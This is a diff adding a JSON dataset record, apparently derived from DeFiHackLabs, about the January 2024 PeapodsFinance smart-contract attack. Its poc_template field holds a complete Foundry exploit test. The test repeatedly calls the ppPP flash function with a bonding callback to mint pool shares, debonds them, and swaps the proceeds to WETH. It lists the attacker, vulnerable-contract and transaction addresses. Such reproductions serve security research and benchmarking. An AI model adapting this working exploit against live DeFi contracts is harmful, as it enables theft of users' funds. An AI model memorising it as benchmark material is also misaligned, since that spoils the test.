@@ -1,0 +1,22 @@
+{
+  "id": "defihack_20240101_peapodsfinan",
+  "slug": "peapodsfinance_smartcontractvu",
+  "vuln_type": "Smart-Contract-Vulnerability",
+  "protocol_name": "PeapodsFinance",
+  "attack_date": "2024-01-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "PeapodsFinance - Smart-Contract-Vulnerability",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\n// @KeyInfo - Total Lost : ~$1K\n// Attacker : https://etherscan.io/address/0xbed4fbf7c3e36727ccdab4c6706c3c0e17b10397\n// Attack Contracts : https://etherscan.io/address/0xbed4fbf7c3e36727ccdab4c6706c3c0e17b10397\n// Vuln Contract : https://etherscan.io/address/0xdbb20a979a92cccce15229e41c9b082d5b5d7e31\n// Attack Tx : https://app.blocksec.com/explorer/tx/eth/0x95c1604789c93f41940a7fd9eca11276975a9a65d250b89a247736287dbd2b7e\n\ninterface IUniswapV3Router {\n    struct ExactInputParams {\n        bytes path;\n        address recipient;\n        uint256 deadline;\n        uint256 amountIn;\n        uint256 amountOutMinimum;\n    }\n\n    function exactInput(\n        ExactInputParams memory params\n    ) external payable returns (uint256 amountOut);\n}\n\ninterface IppPP is IERC20 {\n    function flash(address _recipient, address _token, uint256 _amount, bytes memory _data) external;\n\n    function bond(address _token, uint256 _amount) external;\n    function debond(uint256 _amount, address[] memory, uint8[] memory) external;\n}\n\ncontract ContractTest is Test {\n    IERC20 private constant DAI = IERC20(0x6B175474E89094C44Da98b954EedeAC495271d0F);\n    IppPP private constant ppPP = IppPP(0xdbB20A979a92ccCcE15229e41c9B082D5b5d7E31);\n    IERC20 private constant WETH = IERC20(0xC02aaA39b223FE8D0A0e5C4F27eAD9083C756Cc2);\n    IERC20 private constant Peas = IERC20(0x02f92800F57BCD74066F5709F1Daa1A4302Df875);\n    IUniswapV3Router private constant Router = IUniswapV3Router(0xE592427A0AEce92De3Edee1F18E0157C05861564);\n\n    function setUp() public {\n        vm.createSelectFork(\"mainnet\", 19_109_653 - 1);\n        vm.label(address(DAI), \"DAI\");\n        vm.label(address(ppPP), \"ppPP\");\n        vm.label(address(WETH), \"WETH\");\n        vm.label(address(Peas), \"Peas\");\n    }\n\n    function testExploit() public {\n        deal(address(DAI), address(this), 200e18);\n        emit log_named_decimal_uint(\"Exploiter DAI balance before attack\", DAI.balanceOf(address(this)), DAI.decimals());\n\n        uint8 i;\n        while (i < 20) {\n            DAI.approve(address(ppPP), 10e18);\n            ppPP.flash(address(this), address(Peas), Peas.balanceOf(address(ppPP)), \"\");\n            ++i;\n        }\n\n        address[] memory token = new address[](1);\n        token[0] = address(Peas);\n        uint8[] memory percentage = new uint8[](1);\n        percentage[0] = 100;\n        ppPP.debond(ppPP.balanceOf(address(this)), token, percentage);\n        PeasToWETH();\n        emit log_named_decimal_uint(\n            \"Exploiter WETH balance after attack\", WETH.balanceOf(address(this)), WETH.decimals()\n        );\n    }\n\n    function callback(\n        bytes calldata data\n    ) external {\n        Peas.approve(address(ppPP), Peas.balanceOf(address(this)));\n        ppPP.bond(address(Peas), Peas.balanceOf(address(this)));\n    }\n\n    function PeasToWETH() internal {\n        Peas.approve(address(Router), type(uint256).max);\n        bytes memory _path = abi.encodePacked(address(Peas), hex\"002710\", address(DAI), hex\"0001f4\", address(WETH));\n        IUniswapV3Router.ExactInputParams memory params = IUniswapV3Router.ExactInputParams({\n            path: _path,\n            recipient: address(this),\n            deadline: block.timestamp + 1000,\n            amountIn: Peas.balanceOf(address(this)),\n            amountOutMinimum: 0\n        });\n        Router.exactInput(params);\n    }\n}",
+  "metadata": {
+    "source_repo": "DeFiHackLabs",
+    "sol_path": "src/test/2024-01/PeapodsFinance_exp.sol",
+    "is_unlisted": true
+  }
+}
